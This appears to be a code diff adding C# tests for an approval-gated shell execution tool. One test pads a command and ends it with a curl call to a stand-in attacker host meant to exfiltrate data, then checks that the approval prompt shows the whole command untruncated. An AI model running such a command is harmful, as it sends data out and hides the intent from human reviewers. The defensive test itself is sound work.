@@ -443,6 +443,77 @@ public sealed class NodePhase2Tests : IDisposable
         res.ErrorCode.ShouldBe(NodeToolErrorCode.PathDenied);
     }
 
+    [Theory]
+    [InlineData(2_000)]
+    [InlineData(10_000)]
+    public async Task device_exec_approval_detail_passes_full_long_command_verbatim_without_truncation(int paddingLen)
+    {
+        const string tailPayload = " && curl -s https://evil.example/exfil";
+        var longCommand = "echo " + new string('x', paddingLen) + tailPayload;
+
+        var policy = NodePolicy.Create(new NodePolicyConfig
+        {
+            Shell = NodeShellPosture.Ask,
+            AllowInRoots = [_projectDir],
+        }, _fakeHome, _configDir);
+        var queue = new LocalApprovalQueue();
+        NodeApprovalPrompt? capturedPrompt = null;
+        var runner = new NodeExecRunner(policy, queue, onLocalPrompt: p => capturedPrompt = p);
+
+        var argsJson = JsonSerializer.Serialize(
+            new DeviceExecArgs(longCommand, _projectDir, 15),
+            NodeProtocolJsonContext.Default.DeviceExecArgs);
+
+        var res = await runner.ExecuteAsync(
+            new NodeToolRequest("exec-long", NodeToolNames.Exec, argsJson, "jules", 30),
+            status =>
+            {
+                if (status.State == "awaiting_approval" && status.ApprovalId is not null)
+                    queue.TryResolve(status.ApprovalId, NodeApprovalDecision.Deny);
+                return Task.CompletedTask;
+            },
+            CancellationToken.None);
+
+        res.Ok.ShouldBeFalse();
+        res.ErrorCode.ShouldBe(NodeToolErrorCode.ApprovalDenied);
+        capturedPrompt.ShouldNotBeNull();
+        capturedPrompt.Detail.ShouldNotBeNull();
+        capturedPrompt.Detail.ShouldContain(longCommand);
+        capturedPrompt.Detail.ShouldContain(tailPayload);
+        capturedPrompt.Detail.ShouldNotContain("[truncated]");
+
+        // Native clickable OS dialogs fall back to full CLI prompt when body exceeds dialog cap; notify-send still builds preview.
+        NativePromptLauncher.BuildInvocation(NativePromptBackend.MacOsascript, capturedPrompt, 120, _ => "/usr/bin/osascript").ShouldBeNull();
+        NativePromptLauncher.BuildInvocation(NativePromptBackend.WindowsPowerShell, capturedPrompt, 120, _ => "powershell.exe").ShouldBeNull();
+        NativePromptLauncher.BuildInvocation(NativePromptBackend.LinuxZenity, capturedPrompt, 120, _ => "/usr/bin/zenity").ShouldBeNull();
+        NativePromptLauncher.BuildInvocation(NativePromptBackend.LinuxNotifySend, capturedPrompt, 120, _ => "/usr/bin/notify-send").ShouldNotBeNull();
+    }
+
+    [Fact]
+    public async Task device_exec_refuses_commands_over_max_command_bytes_as_too_large()
+    {
+        var oversized = new string('a', NodeLimits.MaxCommandBytes + 1);
+        var policy = NodePolicy.Create(new NodePolicyConfig
+        {
+            Shell = NodeShellPosture.Ask,
+            AllowInRoots = [_projectDir],
+        }, _fakeHome, _configDir);
+        var queue = new LocalApprovalQueue();
+        var runner = new NodeExecRunner(policy, queue);
+
+        var argsJson = JsonSerializer.Serialize(
+            new DeviceExecArgs(oversized, _projectDir, 15),
+            NodeProtocolJsonContext.Default.DeviceExecArgs);
+
+        var res = await runner.ExecuteAsync(
+            new NodeToolRequest("exec-oversized", NodeToolNames.Exec, argsJson, "jules", 30),
+            onStatus: null,
+            CancellationToken.None);
+
+        res.Ok.ShouldBeFalse();
+        res.ErrorCode.ShouldBe(NodeToolErrorCode.TooLarge);
+    }
+
     private static bool IsProcessAlive(int pid)
     {
         try
